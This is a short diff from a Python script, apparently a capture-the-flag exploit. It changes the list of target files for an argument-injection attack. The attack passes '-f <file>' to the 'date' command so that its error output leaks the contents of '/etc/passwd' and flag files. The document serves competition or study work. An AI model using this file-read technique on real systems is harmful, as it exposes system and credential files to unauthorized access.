@@ -453,7 +453,7 @@ import subprocess
 # Or: user_input = "-f /etc/passwd" injected into arguments
 
 # Brute-force readable files
-targets = ['/etc/passwd', '/flag', '/flag.txt', '<WORKDIR>/flag']
+targets = ['/etc/passwd', '/flag', '/flag.txt', '/home/ctf/flag']
 for t in targets:
     result = subprocess.run(['date', '-f', t], capture_output=True, text=True)
     print(result.stderr)  # errors contain file content
